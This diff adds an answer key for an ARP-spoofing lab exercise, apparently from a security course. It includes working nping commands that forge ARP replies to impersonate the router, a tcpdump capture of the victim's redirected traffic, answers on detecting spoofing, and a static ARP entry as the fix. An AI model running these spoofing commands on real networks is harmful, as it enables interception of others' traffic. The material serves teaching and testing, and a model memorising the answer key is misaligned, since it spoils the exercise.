@@ -1,0 +1,60 @@
+# Answer key for arp-spoofing.
+- - on: victim
+    run: |
+      curl -s -m 8 http://10.0.2.{{s}}/
+      ip neigh show 10.0.1.1 | awk '{print $5}' > /home/student/router-mac.txt
+- - on: attacker
+    timeout: 30
+    run: |
+      ME=$(cat /sys/class/net/eth0/address)
+      ping -c1 -W2 10.0.1.{{n}} >/dev/null
+      VICTIM=$(ip neigh show 10.0.1.{{n}} | awk '{print $5}')
+      sudo nping --arp --arp-type ARP-reply \
+        --arp-sender-mac "$ME" --arp-sender-ip 10.0.1.1 \
+        --arp-target-mac "$VICTIM" --arp-target-ip 10.0.1.{{n}} \
+        --dest-mac "$VICTIM" \
+        -c 30 --delay 500ms 10.0.1.{{n}}
+- - on: attacker
+    run: |
+      setsid sudo tcpdump -n -i eth0 'host 10.0.1.{{n}} and not arp' -w /home/student/redirect.pcap >/tmp/tcapture.log 2>&1 </dev/null &
+      sleep 1
+      ME=$(cat /sys/class/net/eth0/address)
+      ping -c1 -W2 10.0.1.{{n}} >/dev/null
+      VICTIM=$(ip neigh show 10.0.1.{{n}} | awk '{print $5}')
+      sudo nping --arp --arp-type ARP-reply \
+        --arp-sender-mac "$ME" --arp-sender-ip 10.0.1.1 \
+        --arp-target-mac "$VICTIM" --arp-target-ip 10.0.1.{{n}} \
+        --dest-mac "$VICTIM" \
+        -c 30 --delay 500ms 10.0.1.{{n}} &
+      sleep 1
+  - on: victim
+    run: curl -s -m 5 http://10.0.2.{{s}}/ || true
+  - on: attacker
+    run: |
+      sleep 3
+      sudo pkill -INT tcpdump
+      sleep 1
+      sudo chown student /home/student/redirect.pcap
+      tcpdump -n -r /home/student/redirect.pcap udp and src host 10.0.1.{{n}} 2>/dev/null | head -3 | grep -oE '> 10\.0\.2\.[0-9]+\.[0-9]+' | awk -F. '{print $NF}' | sort -u | head -1 > /home/student/captured-port.txt
+    timeout: 30
+- - on: attacker
+    run: |
+      ME=$(cat /sys/class/net/eth0/address)
+      ping -c1 -W2 10.0.1.{{n}} >/dev/null
+      VICTIM=$(ip neigh show 10.0.1.{{n}} | awk '{print $5}')
+      sudo nping --arp --arp-type ARP-reply \
+        --arp-sender-mac "$ME" --arp-sender-ip 10.0.1.1 \
+        --arp-target-mac "$VICTIM" --arp-target-ip 10.0.1.{{n}} \
+        --dest-mac "$VICTIM" \
+        -c 30 --delay 500ms 10.0.1.{{n}} &
+      sleep 1
+  - on: victim
+    run: sudo arp-scan -q -l -I eth0 > /home/student/scan.txt
+  - answers:
+      - "The ARP table of a machine suddenly has a different MAC address for an address it already knew, with no reason (such as a reboot of that machine) for it to change. Another sign: ARP replies arrive that match no request the machine sent."
+      - "ARP replies carry no signature and no check of who is allowed to claim an address; a machine accepts any reply it receives and simply trusts it, updating its table from it."
+- - on: victim
+    run: |
+      mac=$(cat ~/router-mac.txt | tr -d ' \t\r\n')
+      sudo ip neigh replace 10.0.1.1 lladdr "$mac" dev eth0 nud permanent
+      ip neigh show 10.0.1.1
